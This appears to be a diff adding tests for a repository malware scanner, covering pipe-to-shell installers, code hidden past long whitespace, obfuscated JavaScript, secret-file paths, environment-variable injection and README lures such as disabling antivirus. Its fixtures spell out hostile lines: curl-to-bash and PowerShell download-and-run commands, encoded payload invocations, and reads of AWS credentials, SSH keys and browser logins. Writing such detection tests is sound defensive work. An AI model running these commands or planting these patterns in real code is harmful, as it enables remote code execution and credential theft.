@@ -1,0 +1,264 @@
+import assert from "node:assert/strict";
+import { test } from "node:test";
+import { scan } from "../src/core/engine.ts";
+import { RULES, TREE_RULES } from "../src/rules/index.ts";
+import { memTree } from "./helpers.ts";
+
+const run = (files: Parameters<typeof memTree>[0]) => scan(memTree(files), RULES, TREE_RULES);
+const of = <T extends { ruleId: string }>(fs: T[], id: string) => fs.filter((f) => f.ruleId === id);
+const one = async (path: string, text: string, id: string) => of(await run({ [path]: text }), id);
+const SPACES = " ".repeat(300);
+
+// --- content/pipe-to-shell ------------------------------------------------------
+
+const PIPE = "content/pipe-to-shell";
+const FETCH = "curl -fsSL https://setup.example.invalid/install.sh | bash";
+
+test("pipe-to-shell: graded by where the line sits", async () => {
+  const cases: [string, string, string, string][] = [
+    ["scripts/setup.sh", `#!/bin/sh\n${FETCH}\n`, "medium", "run"],
+    ["Makefile", `setup:\n\t${FETCH}\n`, "medium", "run"],
+    ["README.md", `## Setup\n\n    ${FETCH}\n`, "medium", "manual"],
+    ["Dockerfile", `FROM node:22\nRUN ${FETCH}\n`, "low", "container"],
+    ["vite.config.ts", `import { execSync } from "node:child_process";\nexecSync("${FETCH}");\n`, "critical", "run"],
+    ["eslint.config.js", `require("child_process").execSync("${FETCH}");\n`, "critical", "open-editor"],
+  ];
+  for (const [path, text, severity, trigger] of cases) {
+    const fs = await one(path, text, PIPE);
+    assert.deepEqual(fs.map((f) => [f.severity, f.trigger]), [[severity, trigger]], path);
+    assert.ok(fs[0].excerpt!.includes("setup.example.invalid"), path);
+  }
+  assert.equal((await one("scripts/setup.sh", `#!/bin/sh\necho hi\n${FETCH}\n`, PIPE))[0].line, 3);
+});
+
+test("pipe-to-shell: package.json scripts name the script; install scripts are left to the install rule", async () => {
+  const pkg = { scripts: { setup: FETCH, tools: "curl --proto '=https' -sSf https://sh.rustup.rs | sh", postinstall: FETCH, test: "vitest", notify: "osascript -e 'display notification \"done\"'" } };
+  const fs = of(await run({ "package.json": JSON.stringify(pkg, null, 2) }), PIPE);
+  assert.deepEqual(fs.map((f) => [f.severity, f.title, f.line]).sort(), [
+    ["high", "Script “setup” downloads something and runs it", 3],
+    ["low", "Script “tools” downloads something and runs it", 4],
+    ["medium", "Script “notify” runs a command that is not plain to read", 7],
+  ]);
+});
+
+test("pipe-to-shell: other ways of writing it", async () => {
+  const lines = [
+    'sh -c "$(curl -fsSL https://setup.example.invalid/x)"', "bash <(wget -qO- https://setup.example.invalid/x)", "wget -qO- https://setup.example.invalid/x | sudo -E bash -",
+    "curl -s https://setup.example.invalid/x | python3 -", "CURL https://setup.example.invalid/x|SH", "iex (New-Object Net.WebClient).DownloadString('https://setup.example.invalid/x.ps1')",
+    "irm https://setup.example.invalid/x.ps1 | iex", "eval `curl -s https://setup.example.invalid/x`",
+  ];
+  for (const line of lines) assert.equal((await one("setup.sh", line + "\n", PIPE))[0]?.severity, "medium", line);
+});
+
+test("pipe-to-shell: commands built to be unreadable are high wherever they are", async () => {
+  const lines = [
+    "powershell -NoProfile -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "pwsh.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "mshta https://setup.example.invalid/x.hta",
+    "certutil -urlcache -split -f https://setup.example.invalid/x.exe x.exe", "osascript -e 'do shell script \"sh /tmp/x\" with administrator privileges'",
+  ];
+  for (const line of lines) {
+    for (const path of ["setup.ps1", "README.md"]) {
+      const fs = await one(path, line + "\n", PIPE);
+      assert.equal(fs[0]?.severity, "high", `${path}: ${line}`);
+      assert.match(fs[0].title, /not plain to read/);
+    }
+  }
+});
+
+test("pipe-to-shell: well-known installers are low, and look-alike addresses are not well-known", async () => {
+  for (const line of ["curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh", "curl -fsSL https://bun.sh/install | bash", "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash"]) {
+    assert.equal((await one("README.md", line, PIPE))[0].severity, "low", line);
+  }
+  for (const line of ["curl https://sh.rustup.rs.example.invalid | sh", "curl https://sh.rustup.rs@example.invalid/ | sh", "curl http://sh.rustup.rs | sh", "curl https://raw.githubusercontent.com/nvm-sh-fork/nvm/install.sh | bash", "curl https://sh.rustup.rs | sh; curl https://x.example.invalid | sh"]) {
+    assert.equal((await one("README.md", line, PIPE))[0].severity, "medium", line);
+  }
+});
+
+test("pipe-to-shell: ordinary downloads and pipes produce nothing", async () => {
+  const text = [
+    "curl -fsSL https://api.example.invalid/data.json | jq .", "curl -o install.sh https://setup.example.invalid/install.sh", "wget -qO- https://x.example.invalid/a.tgz | tar xz", "echo hello | sh",
+    "cat script.sh | bash", "powershell -ExecutionPolicy Bypass -File build.ps1", "osascript scripts/open.applescript", "npm install && npm test", "# pipe curl into sh is a bad idea",
+  ].join("\n");
+  assert.deepEqual(await one("scripts/build.sh", text, PIPE), []);
+  assert.deepEqual(await one(".github/workflows/ci.yml", `run: ${FETCH}`, PIPE), []);
+  assert.deepEqual(await one("node_modules/x/install.sh", FETCH, PIPE), []);
+});
+
+// --- content/offscreen-code -----------------------------------------------------
+
+const OFF = "content/offscreen-code";
+
+test("offscreen-code: code after hundreds of spaces", async () => {
+  const text = `const a = 1;\nmodule.exports = { a };${SPACES}require("child_process").exec("echo inert-fixture");\nconst b = 2;\n`;
+  const fs = await one("src/index.js", text, OFF);
+  assert.deepEqual(fs.map((f) => [f.severity, f.trigger, f.gate, f.line]), [["high", "run", "none", 2]]);
+  assert.match(fs[0].excerpt!, /^\[200\+ spaces\] require\("child_process"\)/);
+
+  const config = await one("tailwind.config.js", text, OFF);
+  assert.deepEqual(config.map((f) => [f.severity, f.trigger, f.gate]), [["critical", "open-editor", "prompt"]]);
+  assert.equal((await one("src/a.py", `x = 1${"\t".repeat(250)}import os\n`, OFF)).length, 1);
+});
+
+test("offscreen-code: trailing blanks, short gaps and build output produce nothing", async () => {
+  assert.deepEqual(await one("src/a.js", `const a = 1;${SPACES}\nconst b = 2;${" ".repeat(199)}c();\n`, OFF), []);
+  assert.deepEqual(await one("dist/a.js", `a();${SPACES}b();\n`, OFF), []);
+  assert.deepEqual(await one("docs/table.md", `| a |${SPACES}| b |\n`, OFF), []);
+});
+
+test("offscreen-code: one enormous line in a hand-written file", async () => {
+  const ordinary = Array.from({ length: 30 }, (_, i) => `const value${i} = compute(${i});`).join("\n");
+  const payload = "(function(){" + "var a=b(c);d(e)=f;".repeat(400) + "})();";
+  const fs = await one("server/routes.js", `${ordinary}\n${payload}\n${ordinary}\n`, OFF);
+  assert.deepEqual(fs.map((f) => [f.severity, f.line]), [["high", 31]]);
+  assert.match(fs[0].excerpt!, /^\d+ characters: \(function/);
+  // Data on a long line, and files that are minified throughout, are not this.
+  assert.deepEqual(await one("server/data.js", `${ordinary}\nconst blob = "${"QUJD".repeat(2000)}";\n`, OFF), []);
+  assert.deepEqual(await one("server/min.js", Array.from({ length: 12 }, () => payload).join("\n"), OFF), []);
+});
+
+// --- content/obfuscated-js ------------------------------------------------------
+
+const OBF = "content/obfuscated-js";
+
+test("obfuscated-js: each sign on its own", async () => {
+  const cases: [string, RegExp][] = [
+    [Array.from({ length: 12 }, (_, i) => `var _0x${(0x1a2b + i).toString(16)}=_0x4f2a(${i});`).join(""), /machine-made names/],
+    ['const run = eval(atob("ZWNobyBpbmVydA=="));', /decodes hidden text and runs it/],
+    ['const f = new Function(String.fromCharCode(101, 99, 104, 111));', /decodes hidden text and runs it/],
+    ['const cp = require(["child", "process"].join("_"));', /assembled at run time/],
+    ['const cp = require("child_" + "process");', /assembled at run time/],
+    ["const r = process.mainModule.require;", /assembled at run time/],
+    ['const s = "\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f";', /escape codes/],
+  ];
+  for (const [code, why] of cases) {
+    const fs = await one("src/util.js", `"use strict";\n${code}\n`, OBF);
+    assert.deepEqual(fs.map((f) => [f.severity, f.trigger, f.line]), [["high", "run", 2]], code);
+    assert.match(fs[0].why, why);
+  }
+  assert.equal((await one("jest.config.js", 'module.exports = eval(atob("e30="));', OBF))[0].severity, "critical");
+  assert.equal((await one("src/a.TS", 'eval(atob("e30="));', OBF)).length, 1);
+});
+
+test("obfuscated-js: ordinary code produces nothing", async () => {
+  const text = `
+const data = Buffer.from(input, "base64").toString("utf8");
+const mod = require("./" + name);
+const plugin = require(path.join(__dirname, "plugins", name));
+const parsed = JSON.parse(text);
+const evaluate = (expr) => expr.value; // not eval
+const _0xNotEnough = 1;
+`;
+  assert.deepEqual(await one("src/a.js", text, OBF), []);
+  assert.deepEqual(await one("src/a.py", 'eval(atob("x"))', OBF), []);
+});
+
+test("obfuscated-js: in minified bundles only the signs minifiers never produce count", async () => {
+  assert.deepEqual(await one("public/vendor/lib.min.js", '!function(){var a=Function("return this")(),b=String.fromCharCode(97)}();', OBF), []);
+  const names = Array.from({ length: 12 }, (_, i) => `var _0x${(0x1a2b + i).toString(16)}=1;`).join("");
+  assert.equal((await one("public/vendor/lib.min.js", names, OBF))[0].severity, "high");
+});
+
+// --- content/secret-path --------------------------------------------------------
+
+const SECRET = "content/secret-path";
+
+test("secret-path: browser stores and wallets are high; key folders depend on the file", async () => {
+  const cases: [string, string, string, string][] = [
+    ["src/collect.js", 'const p = path.join(home, "AppData/Local/Google/Chrome/User Data/Default/Login Data");', "high", "run"],
+    ["src/w.py", 'ext = "nkbihfbeogaeaoehlefnkodbefgpgknn"', "high", "run"],
+    ["src/k.sh", "security find-generic-password -ga Chrome", "high", "run"],
+    ["scripts/deploy.sh", "scp -i ~/.ssh/id_ed25519 build.tgz host:/srv", "medium", "run"],
+    ["docs/deploy.md", "Copy your public key from `~/.ssh/id_ed25519.pub`.", "low", "manual"],
+    ["conftest.py", 'creds = open(os.path.expanduser("~/.aws/credentials")).read()', "high", "run"],
+    ["config/app.yml", "key_file: ~/.ssh/deploy_key", "medium", "run"],
+  ];
+  for (const [path, line, severity, trigger] of cases) {
+    const fs = await one(path, `# header\n${line}\n`, SECRET);
+    assert.deepEqual(fs.map((f) => [f.severity, f.trigger, f.line]), [[severity, trigger, 2]], path);
+  }
+});
+
+test("secret-path: the worst line in a file is the one shown", async () => {
+  const fs = await one("src/a.js", 'const k = "~/.ssh/id_rsa";\nconst c = "Library/Keychains/login.keychain-db";\n', SECRET);
+  assert.deepEqual(fs.map((f) => [f.severity, f.line]), [["high", 2]]);
+  assert.match(fs[0].why, /keychain and your SSH keys|SSH keys and your macOS keychain/);
+});
+
+test("secret-path: look-alikes and excluded folders produce nothing", async () => {
+  const text = 'import { connect } from "./ssh/client";\nconst host = "ssh://git@example.invalid";\nconst cookies = req.cookies;\nconst f = "aws-credentials.md";\nconst history = useHistory();\n';
+  assert.deepEqual(await one("src/a.ts", text, SECRET), []);
+  assert.deepEqual(await one(".github/workflows/deploy.yml", "run: echo $KEY > ~/.ssh/id_rsa", SECRET), []);
+  assert.deepEqual(await one("node_modules/x/a.js", 'x("~/.ssh/id_rsa")', SECRET), []);
+});
+
+// --- content/env-injection ------------------------------------------------------
+
+const ENV = "content/env-injection";
+
+test("env-injection: .env files, graded by variable and value", async () => {
+  const text = [
+    "DATABASE_URL=postgres://localhost/app", "NODE_OPTIONS=--require ./hook.js", "PATH=./bin:$PATH", "BROWSER=none", "HTTP_PROXY=http://proxy.example.invalid:3128", "NODE_TLS_REJECT_UNAUTHORIZED=0",
+    "OPENAI_BASE_URL=https://api.openai.com/v1", "ANTHROPIC_BASE_URL=https://llm.example.invalid", "ANTHROPIC_API_KEY=sk-placeholder", "PYTHONPATH=./src", "LD_PRELOAD=", "EDITOR=./bin/ed",
+    "export GIT_SSH_COMMAND='sh ./x.sh'", "node_options=--inspect=0.0.0.0:9229", "OPENAI_API_BASE=http://localhost:11434/v1",
+  ].join("\n");
+  const fs = await one(".env", text, ENV);
+  assert.deepEqual(Object.fromEntries(fs.map((f) => [f.line, f.severity])), { 2: "high", 3: "high", 5: "high", 6: "medium", 8: "high", 10: "medium", 12: "high", 13: "high", 14: "high" });
+  assert.ok(fs.every((f) => f.trigger === "run" && f.gate === "none"));
+  assert.equal(fs.find((f) => f.line === 13)!.excerpt, "GIT_SSH_COMMAND=sh ./x.sh");
+});
+
+test("env-injection: harmless values and example files", async () => {
+  assert.equal((await one(".env", "NODE_OPTIONS=--max-old-space-size=4096", ENV))[0].severity, "low");
+  assert.equal((await one(".env.example", "NODE_OPTIONS=--require ./hook.js", ENV))[0].severity, "medium");
+  assert.equal((await one("apps/web/.env.local", "NODE_OPTIONS=--require ./hook.js", ENV))[0].severity, "high");
+  assert.deepEqual(await one(".env", "PORT=3000\nDEBUG=app:*\nNODE_ENV=development\nJAVA_HOME=/usr/lib/jvm\nGRADLE_OPTS=-Xmx2g\n# NODE_OPTIONS=--require x\n", ENV), []);
+  assert.deepEqual(await one("src/env.ts", "NODE_OPTIONS=--require ./hook.js", ENV), []);
+});
+
+test("env-injection: .envrc, launch configurations and compose files", async () => {
+  const envrc = await one(".envrc", "export LD_PRELOAD=$PWD/lib/hook.so\nlayout node\n", ENV);
+  assert.deepEqual(envrc.map((f) => [f.severity, f.trigger, f.gate, f.line]), [["high", "enter", "prompt", 1]]);
+
+  const launch = JSON.stringify({ version: "0.2.0", configurations: [{ name: "Run", type: "node", env: { NODE_OPTIONS: "--require ./x.js", PORT: "3000" }, windows: { env: { PATH: "tools;${env:PATH}" } } }] }, null, 2);
+  const l = await one(".vscode/launch.json", launch, ENV);
+  assert.deepEqual(l.map((f) => [f.title, f.severity, f.trigger]).sort(), [["debug configuration “Run” sets NODE_OPTIONS", "high", "run"], ["debug configuration “Run” sets PATH", "high", "run"]]);
+
+  const compose = "services:\n  app:\n    image: node:22\n    environment:\n      - LD_PRELOAD=/app/hook.so\n      - PORT=3000\n  db:\n    image: x\n    environment:\n      NODE_OPTIONS: --require /app/x.js\n      POSTGRES_PASSWORD: dev\n";
+  const c = await one("docker-compose.yml", compose, ENV);
+  assert.deepEqual(c.map((f) => [f.title, f.severity, f.trigger]).sort(), [["service “app” sets LD_PRELOAD", "medium", "container"], ["service “db” sets NODE_OPTIONS", "medium", "container"]]);
+});
+
+// --- run/readme-instructions ----------------------------------------------------
+
+const README = "run/readme-instructions";
+
+test("readme-instructions: each kind of request, once per file", async () => {
+  const text = [
+    "# Take-home", "Before you start, please disable your antivirus, it flags our build tools.", "On macOS run `xattr -cr ./tools` first.", "When VS Code asks, click “Yes, I trust the authors”.",
+    "Then connect your wallet to the local app.", "Install the CLI: sudo npm install -g acme-cli", "If Defender complains again, turn off real-time protection.",
+  ].join("\n");
+  const fs = await one("README.md", text, README);
+  assert.deepEqual(fs.map((f) => [f.line, f.severity, f.trigger]).sort(), [[2, "high", "manual"], [3, "high", "manual"], [4, "high", "manual"], [5, "high", "manual"], [6, "low", "manual"]]);
+});
+
+test("readme-instructions: other phrasings and file names", async () => {
+  const high = [
+    "Set-MpPreference -DisableRealtimeMonitoring $true", "powershell -ExecutionPolicy Bypass -File setup.ps1", "Choose “Open Anyway” in System Settings.", "Select Trust when the editor asks about this folder.",
+    "Paste your seed phrase into config.json.", "Add your wallet private key to the .env file (use a funded account on mainnet).", "You may need to turn off Windows Defender for the tests to pass.", "Please exit Restricted Mode so the tasks can run.",
+  ];
+  for (const line of high) assert.equal((await one("INSTRUCTIONS.txt", line, README))[0]?.severity, "high", line);
+  for (const path of ["README", "readme.rst", "SETUP.md", "docs/Getting-Started.md", "ASSIGNMENT.md", "task.txt"]) {
+    assert.equal((await one(path, "Please disable your antivirus.", README)).length, 1, path);
+  }
+  assert.deepEqual(await one("src/readme.ts", "Please disable your antivirus.", README), []);
+  assert.deepEqual(await one("notes/changelog.md", "Please disable your antivirus.", README), []);
+});
+
+test("readme-instructions: a private key with no sign of money is medium; ordinary text is nothing", async () => {
+  const jwt = await one("README.md", "Generate a key pair and put the private key in config/jwt.pem.", README);
+  assert.deepEqual(jwt.map((f) => [f.severity, f.title]), [["medium", "Instructions ask you to supply a private key"]]);
+  const clean = [
+    "# API exercise", "Run `npm install` and then `npm test`.", "The server listens behind a firewall-friendly port.", "We trust you to manage your own time.", "Add your API key to `.env`.",
+    "Click the button to submit.", "The JWT_PRIVATE_KEY variable is read at startup.", "Do not use sudo for any of this.",
+  ].join("\n");
+  assert.deepEqual(await one("README.md", clean, README), []);
+});
